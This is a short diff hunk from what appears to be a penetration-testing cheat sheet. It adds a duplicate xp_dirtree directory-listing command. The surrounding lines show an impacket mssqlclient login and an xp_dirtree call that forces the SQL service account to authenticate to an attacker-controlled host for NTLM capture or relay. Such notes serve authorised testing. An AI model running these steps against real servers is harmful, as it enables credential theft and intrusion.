@@ -684,6 +684,7 @@ mssqlclient.py -windows-auth '{{DOMAIN}}'/'{{USERNAME}}':'{{PASSWORD}}'@{{RHOST}
 
 # 2. Inside the session: list a directory on the SQL server
 xp_dirtree 'C:\\'
+xp_dirtree c:\\
 
 # 3. Coerce the SQL service account to you (responder/ntlmrelayx)
 xp_dirtree //{{LHOST}}/randomShare
